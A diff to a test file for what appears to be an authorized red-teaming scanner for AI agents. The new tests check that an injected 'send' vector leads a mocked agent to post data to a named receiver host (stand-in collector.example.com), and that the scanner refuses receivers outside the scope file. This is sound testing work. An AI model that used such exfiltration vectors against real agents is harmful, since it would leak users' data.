@@ -600,8 +600,8 @@ class Public(Inbox):
         return f"https://collector.example.com/{attempt}"
 
 
-def _scope(tmp_path: Path, agent: _Agent, *sinks: str) -> list[str]:
-    scope = {"operator": "Test", "targets": [agent.url], "sinks": list(sinks)}
+def _scope(tmp_path: Path, agent: _Agent, *sinks: str, **more: str) -> list[str]:
+    scope = {"operator": "Test", "targets": [agent.url], "sinks": list(sinks), **more}
     (tmp_path / "scope.yaml").write_text(yaml.safe_dump(scope))
     flags = ["--attest-authorized", "--tools", "live", "--allow-live-tools"]
     return ["--exploit-scope", "scope.yaml", *flags]
@@ -627,6 +627,50 @@ def test_the_scope_file_allows_the_host(agent: _Agent, tmp_path: Path) -> None:
     _scan(tmp_path, *options, receiver="Elsewhere", vector=_vector("send", [SEND]))
     urls = [u for p in agent.sent for u in re.findall(r"https?://\S+", p)]
     assert "inbox.invalid" in {urlsplit(u).hostname for u in urls}
+
+
+def test_a_receiver_at_the_named_public_host_backs_the_finding(
+    agent: _Agent, tmp_path: Path
+) -> None:
+    """Acceptance of spec 243. The agent reaches the inbox in place of the public host."""
+
+    def sends(prompt: str) -> list[tuple[str, dict[str, Any]]]:
+        if found := re.search(r"https://collector\.example\.com(/\d+)", prompt):
+            httpx.post(Inbox.url + found[1], content=_reference(prompt), trust_env=False)
+        return []
+
+    agent.calls = sends
+    options = _scope(
+        tmp_path, agent, "reports.example.invalid", receiver_host="collector.example.com"
+    )
+    report = _scan(tmp_path, *options, receiver="Public", vector=_vector("send", [SEND]))
+    [row] = report["attack_results"]
+    assert row["successful"] is True and row["corroboration"] == "effect_observed"
+    [receipt] = row["receiver_log"]
+    assert receipt["reference_present"] is True
+    assert receipt["target"].startswith("https://collector.example.com/")
+    assert receipt["attempt"] not in receipt["target"]
+    assert report["metadata"]["exploitation"]["receiver_host"] == "collector.example.com"
+    [text] = (tmp_path / "out").glob("*_report.md")
+    assert "Receiver host" in text.read_text(encoding="utf-8")
+
+
+@pytest.mark.parametrize(
+    ("receiver", "named"),
+    [
+        ("Public", "other.example.com"),
+        ("Public", "example.com"),
+        ("Inbox", "collector.example.com"),
+    ],
+)
+def test_a_receiver_away_from_the_named_host_is_refused(
+    agent: _Agent, tmp_path: Path, receiver: str, named: str
+) -> None:
+    options = _scope(tmp_path, agent, "127.0.0.1", receiver_host=named)
+    vector = _vector("send", [SEND])
+    refused = _scan(tmp_path, *options, receiver=receiver, vector=vector, code=1)["output"]
+    assert agent.sent == []
+    assert f"receiver_host in the --exploit-scope file takes only https on {named}" in refused
 
 
 def test_a_dry_run_asks_for_no_address(agent: _Agent, tmp_path: Path) -> None:
